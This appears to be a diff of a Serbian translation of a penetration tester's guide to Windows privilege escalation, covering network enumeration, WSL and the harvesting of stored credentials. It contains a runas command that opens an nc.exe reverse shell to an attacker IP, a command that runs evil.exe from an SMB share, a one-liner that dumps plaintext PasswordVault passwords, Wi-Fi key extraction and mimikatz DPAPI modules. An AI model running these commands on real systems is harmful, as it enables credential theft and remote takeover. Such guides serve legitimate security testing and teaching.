-- Generišite upozorenje kada korisnik napravi `C:\node_modules` ili tamo upiše nove `.js` datoteke/pakete.
-- Potražite procese visokog integriteta koji čitaju iz `C:\node_modules\*`.
-- U produkciji uključite sve zavisnosti izvršnog okruženja u pakete i proverite upotrebu `optionalDependencies`.
-- Pregledajte kôd trećih strana i potražite obrasce `try { require("...") } catch {}` koji ne prijavljuju greške.
-- Onemogućite opcionalne provere ako ih biblioteka podržava (na primer, neke `ws` implementacije mogu izbeći zastarelu proveru `utf-8-validate` pomoću `WS_NO_UTF_8_VALIDATE=1`).
+- Podesite upozorenje kada korisnik napravi `C:\node_modules` ili tamo upiše nove `.js` datoteke/pakete.
+- Potražite procese visokog nivoa integriteta koji čitaju iz `C:\node_modules\*`.
+- Uključite sve zavisnosti potrebne tokom izvršavanja u produkcioni paket i proverite upotrebu `optionalDependencies`.
+- Pregledajte kod trećih strana radi pronalaženja obrazaca u kojima se `try { require("...") } catch {}` izvodi bez prijavljivanja greške.
+- Onemogućite opcione provere kada biblioteka to podržava (na primer, u nekim okruženjima sa `ws` može se izbeći zastarela provera `utf-8-validate` pomoću `WS_NO_UTF_8_VALIDATE=1`).
 
-## Mreža
+## <span class="translation-source-anchor" id="network"></span>Mreža
 
-### Deljeni resursi
+### <span class="translation-source-anchor" id="shares"></span>Deljeni resursi
 
 ```bash
 net view #Get a list of computers
@@ -1305,15 +1305,15 @@ net use x: \\computer\share #Mount the share locally
 net share #Check current shares
 ```
 
-### datoteka hosts
+### <span class="translation-source-anchor" id="datoteka-hosts"></span><span class="translation-source-anchor" id="hosts-file"></span>датотека hosts
 
-Proverite da li su u datoteci hosts hardkodirani drugi poznati računari.
+Проверите да ли у датотеци hosts постоје други познати рачунари који су у њој унапред наведени.
 
 ```
 type C:\Windows\System32\drivers\etc\hosts
 ```
 
-### Mrežni interfejsi i DNS
+### <span class="translation-source-anchor" id="network-interfaces--dns"></span>Mrežni interfejsi i DNS
 
 ```
 ipconfig /all
@@ -1321,46 +1321,46 @@ Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
 Get-DnsClientServerAddress -AddressFamily IPv4 | ft
 ```
 
-### Otvoreni portovi
+### <span class="translation-source-anchor" id="open-ports"></span>Otvoreni portovi
 
-Proverite da li su **ograničene usluge** dostupne spolja.
+Proverite spolja da li postoje **servisi sa ograničenim pristupom**.
 
 ```bash
 netstat -ano #Opened ports?
 ```
 
-Za lokalni listener, povežite njegov PID sa vlasnikom procesa, putanjom izvršne datoteke i servisom ili zakazanim zadatkom koji ga pokreće. Servis za daljinsko upravljanje može omogućiti pristup kao njegov desktop korisnik samo ako to dozvoljavaju njegova autentifikacija i kontrole komandi. Prilagođena TCP aplikacija koja radi pod nalogom sa višim privilegijama zaseban je cilj za proveru: listener i putanja binarne datoteke pasivni su tragovi, dok ruta za iskorišćavanje oštećenja memorije zahteva analizu baš te binarne datoteke i ulaza koji joj je dostupan. Ako izgleda da izloženi port pripada sistemskom procesu, uporedite ga sa [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) pre nego što utvrdite koja je pozadinska usluga u pitanju; samo pravilo za prosleđivanje ne dokazuje da je odredište dostupno ili ranjivo.
+Za lokalni proces koji osluškuje port, povežite njegov PID sa vlasnikom procesa, putanjom izvršne datoteke i svakom uslugom ili zakazanim zadatkom koji ga pokreće. Usluga za daljinsko upravljanje može omogućiti pristup sa pravima korisnika na čijoj se radnoj površini izvršava samo ako to dozvoljavaju njeni mehanizmi autentifikacije i kontrole komandi. Prilagođena TCP aplikacija koja radi pod nalogom sa višim privilegijama zaseban je predmet provere: proces koji osluškuje port i putanja binarne datoteke samo su polazni tragovi, dok putanja za iskorišćavanje oštećenja memorije nakon autentifikacije zahteva analizu upravo te binarne datoteke i ulaza do kojeg se može pristupiti. Ako izgleda da otvoreni port pripada sistemskom procesu, uporedite ga sa [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) pre nego što utvrdite kojoj usluzi u pozadini pripada; samo pravilo za prosleđivanje ne dokazuje da je odredište dostupno ili ranjivo.
 
-### Tabela rutiranja
+### <span class="translation-source-anchor" id="routing-table"></span>Tabela rutiranja
 
 ```
 route print
 Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex
 ```
 
-### ARP tabela
+### <span class="translation-source-anchor" id="arp-table"></span>ARP tabela
 
 ```
 arp -A
 Get-NetNeighbor -AddressFamily IPv4 | ft ifIndex,IPAddress,L
 ```
 
-### Pravila zaštitnog zida
+### <span class="translation-source-anchor" id="firewall-rules"></span>Pravila zaštitnog zida
 
-[**Pogledajte ovu stranicu za komande povezane sa zaštitnim zidom**](../basic-cmd-for-pentesters.md#firewall) **(prikazivanje pravila, kreiranje pravila, isključivanje, isključivanje...)**
+[**Pogledajte ovu stranicu za komande povezane sa zaštitnim zidom**](../basic-cmd-for-pentesters.md#firewall) **(izlistavanje pravila, kreiranje pravila, isključivanje, isključivanje...)**
 
 Više[ komandi za enumeraciju mreže ovde](../basic-cmd-for-pentesters.md#network)
 
-### Windows podsistem za Linux (wsl)
+### <span class="translation-source-anchor" id="windows-subsystem-for-linux-wsl"></span>Windows podsistem za Linux (wsl)
 
 ```bash
 C:\Windows\System32\bash.exe
 C:\Windows\System32\wsl.exe
 ```
 
-Binarni fajl `bash.exe` može se pronaći i u `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe`
+Binarna datoteka `bash.exe` može se pronaći i u `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe`
 
-Ako dobijete root korisnika, možete osluškivati na bilo kom portu (kada prvi put upotrebite `nc.exe` za osluškivanje na portu, pojaviće se GUI prozor sa pitanjem da li `nc` treba da bude dozvoljen kroz firewall).
+Ako dobijete pristup kao root korisnik, možete slušati na bilo kom portu (kada prvi put upotrebite `nc.exe` za slušanje na portu, pojaviće se GUI upit da li zaštitni zid treba da dozvoli `nc`).
 
 ```bash
 wsl whoami
@@ -1369,15 +1369,15 @@ wsl whoami
 wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
 ```
 
-Da biste lako pokrenuli bash kao root, možete da probate `--default-user root`
+Da biste lako pokrenuli bash kao root, možete pokušati `--default-user root`
 
-Možete da istražite `WSL` sistem datoteka u fascikli `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
+Sistem datoteka `WSL` možete istražiti u fascikli `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\`
 
-Linux `root` unutar WSL-a sam po sebi ne daje administratorska prava u Windowsu. Ako trenutni Windows identitet može da čita sistem datoteka distribucije, pregledajte datoteke istorije shell-a (uključujući `/root/.bash_history`) i potražite komande koje su možda zabeležile akreditive; za eskalaciju je i dalje potreban važeći nalog sa višim privilegijama i dozvoljen način autentifikacije. Raspored `LocalState\rootfs` važi za starije WSL instalacije; WSL 2 obično skladišti distribuciju na virtuelnom disku [`ext4.vhdx`](https://learn.microsoft.com/en-us/windows/wsl/disk-space), zato prvo utvrdite stvarnu distribuciju i putanju skladišta. Izbegavajte ispisivanje sadržaja istorije tokom automatizovanog popisivanja.
+Linux `root` unutar WSL-a sam po sebi ne daje administratorska prava u Windows-u. Ako trenutni Windows identitet može da čita sistem datoteka distribucije, pregledajte datoteke istorije komandne ljuske (uključujući `/root/.bash_history`) radi komandi u kojima su možda zabeleženi podaci za prijavu; za podizanje privilegija i dalje su potrebni važeći nalog s višim privilegijama i dozvoljen način autentifikacije. Raspored `LocalState\rootfs` važi za starije instalacije WSL-a; WSL 2 obično čuva distribuciju na [`ext4.vhdx` virtuelnom disku](https://learn.microsoft.com/en-us/windows/wsl/disk-space), pa najpre utvrdite koja je distribucija u pitanju i gde se nalazi njeno skladište. Izbegavajte ispisivanje sadržaja istorije tokom automatizovanog prikupljanja podataka.
 
-## Windows akreditivi
+## <span class="translation-source-anchor" id="windows-akreditivi"></span><span class="translation-source-anchor" id="windows-credentials"></span>Windows podaci za prijavu
 
-### Winlogon akreditivi
+### <span class="translation-source-anchor" id="winlogon-akreditivi"></span><span class="translation-source-anchor" id="winlogon-credentials"></span>Winlogon podaci za prijavu
 
 ```bash
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" 2>nul | findstr /i "DefaultDomainName DefaultUserName DefaultPassword AltDefaultDomainName AltDefaultUserName AltDefaultPassword LastUsedUsername"
@@ -1391,18 +1391,18 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDef
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDefaultPassword
 ```
 
-Treat `DefaultUserName` and `DefaultDomainName` as account context, not credentials. A nonempty `DefaultPassword` or `AltDefaultPassword` value is a registry finding containing a plaintext password. If `AutoAdminLogon=1` but no plaintext password is readable, that is only an indication: [Sysinternals Autologon can store the password as an LSA secret](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), and ordinary registry reads do not establish whether that secret exists or can be retrieved. Review access rights and the actual logon configuration before reporting a credential exposure.
+Tretirajte `DefaultUserName` i `DefaultDomainName` kao podatke o nalogu, a ne kao akreditive. Neprazna vrednost `DefaultPassword` ili `AltDefaultPassword` predstavlja nalaz lozinke u registru u običnom tekstu. Ako je prisutan `AutoAdminLogon=1`, ali nijedna lozinka u običnom tekstu nije čitljiva, to je samo trag: [Sysinternals Autologon može da čuva lozinku kao LSA tajnu](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), a obično čitanje registra ne može da utvrdi da li ta tajna postoji niti da li se može preuzeti. Pre nego što prijavite izloženost akreditiva, proverite prava pristupa i stvarnu konfiguraciju prijavljivanja.
 
-### Credential Manager / Windows Vault
+### <span class="translation-source-anchor" id="credential-manager--windows-vault"></span><span class="translation-source-anchor" id="credentials-manager--windows-vault"></span>Menadžer akreditiva / Windows trezor
 
-From [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
-Windows Vault čuva korisničke akreditive za servere, veb-sajtove i druge programe koje **Windows** može da koristi za **automatsko prijavljivanje korisnika**. Na prvi pogled može delovati da korisnici mogu da čuvaju akreditive za sajtove kao što su Facebook, Twitter ili Gmail i da se pregledači automatski prijavljuju, ali to ne funkcioniše tako.
+Sa [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
+Windows Vault čuva korisničke akreditive za servere, veb-sajtove i druge programe koje **Windows** može da koristi za **automatsko prijavljivanje korisnika**. Na prvi pogled, moglo bi delovati da korisnici mogu da sačuvaju akreditive za sajtove kao što su Facebook, Twitter ili Gmail i da se pregledači zatim automatski prijavljuju, ali to ne funkcioniše tako.
 
-Windows Vault čuva akreditive pomoću kojih Windows može automatski da prijavi korisnike. To znači da svaka **Windows aplikacija kojoj su potrebni akreditivi za pristup resursu** (serveru ili veb-sajtu) **može da koristi ovaj Credential Manager** i Windows Vault, kao i da koristi dostavljene akreditive umesto da korisnici stalno unose korisničko ime i lozinku.
+Windows Vault čuva akreditive pomoću kojih Windows može automatski da prijavi korisnike. To znači da svaka **Windows aplikacija kojoj su potrebni akreditivi za pristup resursu** (serveru ili veb-sajtu) **može da koristi ovaj Credential Manager** i Windows Vault, pa da upotrebi sačuvane akreditive umesto da korisnici svaki put unose korisničko ime i lozinku.
 
-Ako aplikacije ne komuniciraju sa Credential Manager-om, mislim da ne mogu da koriste akreditive za određeni resurs. Dakle, ako vaša aplikacija želi da koristi vault, trebalo bi nekako da **komunicira sa Credential Manager-om i zatraži akreditive za taj resurs** iz podrazumevanog skladišnog vault-a.
+Ako aplikacije ne komuniciraju sa Credential Manager-om, mislim da ne mogu da koriste akreditive za određeni resurs. Dakle, ako vaša aplikacija želi da koristi trezor, trebalo bi da na neki način **komunicira sa menadžerom akreditiva i zatraži akreditive za taj resurs** iz podrazumevanog trezora.
 
-Koristite `cmdkey` da biste izlistali sačuvane akreditive na računaru.
+Koristite `cmdkey` da izlistate akreditive sačuvane na računaru.
 
 ```bash
 cmdkey /list
@@ -1412,25 +1412,25 @@ Currently stored credentials:
  User: WORKGROUP\Administrator
 ```
 
-Zatim možete koristiti `runas` sa opcijom `/savecred` da biste upotrebili sačuvane akreditive. Sledeći primer pokreće udaljeni binarni fajl preko SMB deljenog resursa.
+Zatim možete da koristite `runas` sa opcijama `/savecred` da biste upotrebili sačuvane akreditive. Sledeći primer pokreće udaljenu izvršnu datoteku preko SMB deljenog resursa.
 
 ```bash
 runas /savecred /user:WORKGROUP\Administrator "\\10.XXX.XXX.XXX\SHARE\evil.exe"
 ```
 
-Korišćenje `runas` sa dostavljenim akreditivima.
+Korišćenje `runas` sa datim skupom akreditiva.
 
 ```bash
 C:\Windows\System32\runas.exe /env /noprofile /user:<username> <password> "c:\users\Public\nc.exe -nc <attacker-ip> 4444 -e cmd.exe"
 ```
 
-Imajte na umu da se mogu koristiti mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html) ili modul [Empire Powershells](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1).
+Imajte na umu da mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html), ili iz [Empire Powershells modula](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1).
 
-### UWP PasswordVault / Credential Locker
+### <span class="translation-source-anchor" id="uwp-passwordvault--credential-locker"></span>UWP PasswordVault / Skladište akreditiva
 
-Moderne Windows UWP aplikacije, Microsoft Edge i moderne sistemske usluge čuvaju tokene za autentifikaciju i lozinke u otvorenom tekstu unutar Universal Windows Platform (UWP) `PasswordVault` (dostupan i kao `Web Credentials` u `vaultcmd`). Ovaj prostor za skladištenje izolovan je po sesijama i može se dešifrovati nativno, bez administratorskih prava ili prava `SeDebugPrivilege`.
+Moderne Windows UWP aplikacije, Microsoft Edge i moderne sistemske usluge čuvaju tokene za autentifikaciju i lozinke u običnom tekstu unutar univerzalne Windows platforme (UWP) `PasswordVault` (takođe izloženo kao `Web Credentials` u `vaultcmd`). Ovaj prostor za skladištenje izolovan je po sesiji i može se nativno dešifrovati bez administratorskih ili `SeDebugPrivilege` prava.
 
-Izvršite ovu PowerShell komandu u aktivnoj sesiji korisnika da biste odmah izlistali i dešifrovali sva sačuvana korisnička imena i lozinke u otvorenom tekstu:
+Izvršite ovu PowerShell komandu u aktivnoj sesiji korisnika da biste odmah izvukli i dešifrovali sva sačuvana korisnička imena i lozinke u običnom tekstu:
 
 ```ps1
 [void][Windows.Security.Credentials.PasswordVault,Windows.Security.Credentials,ContentType=WindowsRuntime]; $v = New-Object Windows.Security.Credentials.PasswordVault; $v.RetrieveAll() | ForEach-Object { try { $_.RetrievePassword(); $_ } catch {} } | Select-Object Resource, UserName, Password | Format-List
@@ -1438,20 +1438,20 @@ Izvršite ovu PowerShell komandu u aktivnoj sesiji korisnika da biste odmah izli
 
 ### DPAPI
 
-**Data Protection API (DPAPI)** pruža metod za simetrično šifrovanje podataka, koji se pretežno koristi u operativnom sistemu Windows za simetrično šifrovanje privatnih ključeva asimetričnog šifrovanja. Ovo šifrovanje koristi korisničku ili sistemsku tajnu kao značajan doprinos entropiji.
+**API za zaštitu podataka (DPAPI)** pruža metod za simetrično šifrovanje podataka, koji se u operativnom sistemu Windows pretežno koristi za simetrično šifrovanje asimetričnih privatnih ključeva. Ovo šifrovanje koristi korisničku ili sistemsku tajnu kao značajan izvor entropije.
 
-**DPAPI omogućava šifrovanje ključeva pomoću simetričnog ključa izvedenog iz korisnikovih tajni za prijavljivanje**. U slučajevima kada se koristi sistemsko šifrovanje, ono koristi sistemske tajne za autentifikaciju domena.
+**DPAPI omogućava šifrovanje ključeva pomoću simetričnog ključa izvedenog iz korisnikovih tajnih podataka za prijavljivanje**. Kada se šifrovanje obavlja na nivou sistema, koriste se tajni podaci za autentifikaciju sistema na domenu.
 
-Korisnički RSA ključevi šifrovani pomoću DPAPI-ja čuvaju se u direktorijumu `%APPDATA%\Microsoft\Protect\{SID}`, gde `{SID}` predstavlja korisnikov [Security Identifier](https://en.wikipedia.org/wiki/Security_Identifier). **DPAPI ključ, koji se nalazi u istoj datoteci kao i master key koji štiti korisnikove privatne ključeve**, obično se sastoji od 64 bajta nasumičnih podataka. (Važno je napomenuti da je pristup ovom direktorijumu ograničen, pa se njegov sadržaj ne može izlistati pomoću komande `dir` u CMD-u, ali se može izlistati kroz PowerShell.)
+Šifrovani korisnički RSA ključevi koji koriste DPAPI čuvaju se u direktorijumu `%APPDATA%\Microsoft\Protect\{SID}`, gde `{SID}` predstavlja korisnikov [bezbednosni identifikator](https://en.wikipedia.org/wiki/Security_Identifier). **DPAPI ključ se nalazi u istoj datoteci kao i glavni ključ koji štiti korisnikove privatne ključeve** i obično se sastoji od 64 bajta nasumičnih podataka. (Važno je napomenuti da je pristup ovom direktorijumu ograničen: njegov sadržaj ne može se izlistati komandom `dir` u CMD-u, ali se može izlistati pomoću PowerShell-a).
 
 ```bash
 Get-ChildItem  C:\Users\USER\AppData\Roaming\Microsoft\Protect\
 Get-ChildItem  C:\Users\USER\AppData\Local\Microsoft\Protect\
 ```
 
-Možete koristiti **mimikatz module** `dpapi::masterkey` sa odgovarajućim argumentima (`/pvk` ili `/rpc`) da biste ga dešifrovali.
+Možete koristiti **mimikatz modul** `dpapi::masterkey` sa odgovarajućim argumentima (`/pvk` ili `/rpc`) da ga dešifrujete.
 
-**Datoteke sa kredencijalima zaštićene glavnom lozinkom** obično se nalaze u:
+**Datoteke sa akreditivima zaštićene glavnom lozinkom** obično se nalaze u:
 
 ```bash
 dir C:\Users\username\AppData\Local\Microsoft\Credentials\
@@ -1460,21 +1460,21 @@ Get-ChildItem -Hidden C:\Users\username\AppData\Local\Microsoft\Credentials\
 Get-ChildItem -Hidden C:\Users\username\AppData\Roaming\Microsoft\Credentials\
 ```
 
-Možete koristiti **mimikatz modul** `dpapi::cred` sa odgovarajućim `/masterkey` da biste dešifrovali.\
-Možete **izvući mnogo DPAPI** **masterkeys** iz **memorije** pomoću modula `sekurlsa::dpapi` (ako ste root).
+Možete koristiti **mimikatz modul** `dpapi::cred` sa odgovarajućim `/masterkey` za dešifrovanje.\
+Možete **izvući mnogo DPAPI** **glavnih ključeva** iz **memorije** pomoću modula `sekurlsa::dpapi` (ako ste root).
 
 
 {{#ref}}
 dpapi-extracting-passwords.md
 {{#endref}}
 
-### PowerShell akreditivi
+### <span class="translation-source-anchor" id="powershell-credentials"></span>PowerShell akreditivi
 
-**PowerShell akreditivi** se često koriste za **skriptovanje** i zadatke automatizacije kao praktičan način za čuvanje šifrovanih akreditiva. Akreditivi su zaštićeni pomoću **DPAPI**, što obično znači da ih može dešifrovati samo isti korisnik na istom računaru na kojem su napravljeni.
+**PowerShell akreditivi** se često koriste za **skriptovanje** i automatizaciju, jer omogućavaju praktično čuvanje šifrovanih akreditiva. Akreditivi su zaštićeni pomoću **DPAPI**, što obično znači da ih može dešifrovati samo isti korisnik na istom računaru na kojem su kreirani.
 
-Izvezeni akreditiv može imati proizvoljno ime datoteke ili putanju `.xml`. Kada skripta ili popis datoteka ukaže na njega, pronađite stvarnu direktorijumsku putanju profila naloga, umesto da pretpostavite `C:\Users`: [Windows može da smesti profile na druge lokacije](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Čitljiva datoteka samo je trag; [Windows `Export-Clixml` vezuje šifrovani akreditiv za korisnika i računar koji su ga izvezli](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), a svaki oporavljeni nalog mora zasebno da ima važeća ovlašćenja za željeni servis. Najpre pregledajte putanje i ACL-ove, bez ispisivanja šifrovanih ili tekstualnih vrednosti tokom uobičajenog popisivanja.
+Izvezeni akreditiv može imati proizvoljan naziv datoteke ili putanju `.xml`. Kada skripta ili popis datoteka ukaže na njega, utvrdite stvarni direktorijum profila naloga umesto da pretpostavite da je to `C:\Users`: [Windows može da smesti profile i na druga mesta](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Datoteka koja može da se pročita samo je trag; [Windows `Export-Clixml` vezuje šifrovani akreditiv za korisnika koji ga je izvezao i za računar](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), a svaki nalog čiji su akreditivi pribavljeni mora zasebno imati važeća prava za predviđeni servis. Najpre pregledajte putanje i ACL-ove, bez ispisivanja šifrovanih vrednosti ili vrednosti u običnom tekstu tokom rutinskog pregleda.
 
-Da biste **dešifrovali** PowerShell akreditive iz datoteke koja ih sadrži, možete da uradite sledeće:
+Da biste **dešifrovali** PS akreditiv iz datoteke koja ga sadrži, možete uraditi sledeće:
 
 ```bash
 PS C:\> $credential = Import-Clixml -Path 'C:\pass.xml'
@@ -1487,7 +1487,7 @@ PS C:\htb> $credential.GetNetworkCredential().password
 JustAPWD!
 ```
 
-### Wi-Fi
+### <span class="translation-source-anchor" id="wifi"></span>Wi-Fi
 
 ```bash
 #List saved Wifi using
@@ -1498,44 +1498,44 @@ netsh wlan show profile <SSID> key=clear
 cls & echo. & for /f "tokens=3,* delims=: " %a in ('netsh wlan show profiles ^| find "Profile "') do @echo off > nul & (netsh wlan show profiles name="%b" key=clear | findstr "SSID Cipher Content" | find /v "Number" & echo.) & @echo on*
 ```
 
-### Sačuvane RDP veze
+### <span class="translation-source-anchor" id="saved-rdp-connections"></span>Sačuvane RDP veze
 
-Možete ih pronaći u `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers`\
-i u `HKCU\Software\Microsoft\Terminal Server Client\Servers`
+Možete ih pronaći na `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers\`\
+i u `HKCU\Software\Microsoft\Terminal Server Client\Servers\`
 
-### Nedavno pokrenute komande
+### <span class="translation-source-anchor" id="nedavno-pokrenute-komande"></span><span class="translation-source-anchor" id="recently-run-commands"></span>Nedavno izvršene komande
 
 ```
 HCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 HKCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 ```
 
-### **Menadžer akreditiva za udaljenu radnu površinu**
+### <span class="translation-source-anchor" id="menadžer-akreditiva-za-udaljenu-radnu-površinu"></span><span class="translation-source-anchor" id="remote-desktop-credential-manager"></span>**Менаџер акредитива за удаљену радну површину**
 
 ```
 %localappdata%\Microsoft\Remote Desktop Connection Manager\RDCMan.settings
 ```
 
-Koristite Mimikatz modul `dpapi::rdg` sa odgovarajućim `/masterkey` da biste **dešifrovali sve .rdg datoteke**\
-Možete **izvući mnoge DPAPI masterkey ključeve** iz memorije pomoću Mimikatz modula `sekurlsa::dpapi`
+Koristite modul **Mimikatz** `dpapi::rdg` uz odgovarajuće `/masterkey` da biste **dešifrovali sve .rdg datoteke**\
+Možete **izdvojiti mnoge DPAPI master ključeve** iz memorije pomoću Mimikatz modula `sekurlsa::dpapi`
 
-**mRemoteNG koristi drugačije skladište veza.** Pregledajte čitljive XML datoteke u `%APPDATA%\mRemoteNG` i fasciklama Documents korisnika, uključujući datoteke sa uobičajenim imenima kao što je `config.xml`. Utvrdite šemu veza i šifrovane atribute `Password` pre nego što XML datoteku smatrate mogućim izvorom akreditiva. Sačuvana vrednost nije DPAPI/RDCMan lozinka; oporavak zavisi od postavki šifrovanja datoteke i od toga da li je korišćena prilagođena glavna lozinka. Izbegavajte ispisivanje šifrovanih vrednosti tokom opsežnog pretraživanja.
+**mRemoteNG koristi drugačije skladište konekcija.** Pregledajte čitljive XML datoteke pod `%APPDATA%\mRemoteNG` i u korisničkoj fascikli Documents, uključujući datoteke sa običnim imenima kao što je `config.xml`. Utvrdite šemu konekcija i šifrovane atribute `Password` pre nego što neku XML datoteku smatrate tragom za pronalaženje kredencijala. Sačuvana vrednost nije DPAPI/RDCMan lozinka; mogućnost njenog otkrivanja zavisi od podešavanja šifrovanja datoteke i od toga da li je korišćena prilagođena glavna lozinka. Izbegavajte ispisivanje šifrovanih vrednosti tokom opsežnog pretraživanja.
 
-**Izvezi profila Remote Desktop Plus** mogu biti čitljivi i u korisničkim direktorijumima ili deljenoj administrativnoj fascikli. Nasleđeni izvoz `profiles.xml` sadrži unose `Data/Profile` sa elementima `ProfileName`, `Password` i `Secure`. Neprazan element lozinke smatrajte mogućim izvorom akreditiva, ali ga nemojte ispisivati niti pretpostavljati da je u čistom tekstu: [dobavljač navodi](https://www.donkz.nl/) da zaštita profila može biti vezana za nalog i računar na kojima je profil kreiran ili konfigurisana uz slabiju zaštitu. Proverite poreklo datoteke i uslove oporavka pre nego što se oslonite na nju.
+**Izvezene datoteke profila Remote Desktop Plus** mogu biti čitljive i u korisničkim direktorijumima ili deljenoj fascikli za administraciju. Starija izvezena datoteka `profiles.xml` sadrži stavke `Data/Profile` sa elementima `ProfileName`, `Password` i `Secure`. Element lozinke koji nije prazan smatrajte tragom za pronalaženje kredencijala, ali ga nemojte ispisivati niti pretpostavljati da je u obliku običnog teksta: [proizvođač napominje](https://www.donkz.nl/) da zaštita profila može biti vezana za nalog i računar na kojima je profil napravljen ili manje strogo podešena. Proverite poreklo datoteke i uslove za otkrivanje lozinke pre nego što se oslonite na nju.
 
-### Sticky Notes
+### <span class="translation-source-anchor" id="sticky-notes"></span>Lepljive beleške
 
-Ljudi često koriste aplikaciju Sticky Notes na Windows radnim stanicama da bi **sačuvali lozinke** i druge informacije, ne shvatajući da je u pitanju datoteka baze podataka. Ova datoteka se nalazi na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` i uvek vredi potražiti je i pregledati.
+Ljudi često koriste aplikaciju StickyNotes na Windows radnim stanicama da **čuvaju lozinke** i druge informacije, ne shvatajući da je reč o datoteci baze podataka. Ova datoteka se nalazi na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` i uvek je vredi potražiti i pregledati.
 
-Ljudi ponekad čuvaju lozinke i druge informacije u aplikacijama za lepljive beleške. Microsoftova upakovana aplikacija Sticky Notes obično čuva beleške na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; starije ili drugačije aplikacije mogu koristiti druga skladišta u korisničkom profilu, uključujući LevelDB. Utvrdite koja je aplikacija instalirana i koji format skladišta koristi pre nego što odsustvo SQLite datoteke protumačite kao odsustvo beleški.
+Ljudi ponekad čuvaju lozinke i druge informacije u aplikacijama za lepljive beleške. Microsoftova paketna aplikacija Sticky Notes obično čuva beleške na putanji `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite`; starije ili drugačije aplikacije mogu koristiti druga skladišta u korisničkom profilu, uključujući LevelDB. Utvrdite koja je aplikacija instalirana i koji format skladištenja koristi pre nego što odsustvo SQLite datoteke protumačite kao odsustvo beležaka.
 
-Ako Sticky Notes koristi SQLite zapisivanje unapred (WAL), kopija datoteke `plum.sqlite` sama po sebi može izostaviti nedavno potvrđene beleške. Sačuvajte odgovarajuću datoteku `plum.sqlite-wal` zajedno sa doslednom kopijom baze podataka i uključite `plum.sqlite-shm` ako je dostupna; indeks zajedničke memorije može ponovo da se izgradi, ali WAL je deo trajnog stanja baze podataka. Pogledajte [SQLite dokumentaciju za WAL](https://www.sqlite.org/wal.html). Beleška koja sadrži ime naloga ili lozinku samo je mogući izvor akreditiva: zasebno proverite nalog, dozvoljeni pristup i ponovnu upotrebu lozinke. Šifrovan zapis iz menadžera lozinki dodatno zahteva stvarni ključ za dešifrovanje i tumačenje specifično za aplikaciju da bi mogao da potvrdi prijavu sa višim privilegijama.
+Ako Sticky Notes koristi SQLite evidentiranje sa upisom unapred, kopija same datoteke `plum.sqlite` može izostaviti nedavno potvrđene beleške. Sačuvajte odgovarajuću datoteku `plum.sqlite-wal` uz konzistentnu kopiju baze podataka i uključite `plum.sqlite-shm` kada je dostupna; indeks deljene memorije može se ponovo izgraditi, ali WAL je deo trajnog stanja baze podataka. Pogledajte [SQLite dokumentaciju o WAL-u](https://www.sqlite.org/wal.html). Beleška koja sadrži ime naloga ili lozinku samo je trag za pronalaženje kredencijala: zasebno proverite nalog, dozvoljeni pristup i ponovnu upotrebu lozinke. Šifrovani zapis iz menadžera lozinki dodatno zahteva stvarni ključ za dešifrovanje i tumačenje specifično za aplikaciju pre nego što može da potvrdi mogućnost prijavljivanja sa višim privilegijama.
 
 ### AppCmd.exe
 
-**Imajte na umu da za oporavak lozinki iz AppCmd.exe morate biti Administrator i pokrenuti ga na nivou High Integrity.**\
+**Imajte u vidu da za otkrivanje lozinki pomoću AppCmd.exe morate biti Administrator i raditi na visokom nivou integriteta.**\
 **AppCmd.exe** se nalazi u direktorijumu `%systemroot%\system32\inetsrv\`.\
-Ako ova datoteka postoji, moguće je da su konfigurisani neki **akreditivi** koje je moguće **oporaviti**.
+Ako ova datoteka postoji, moguće je da su neki **kredencijali** konfigurisani i da se mogu **otkriti**.
 
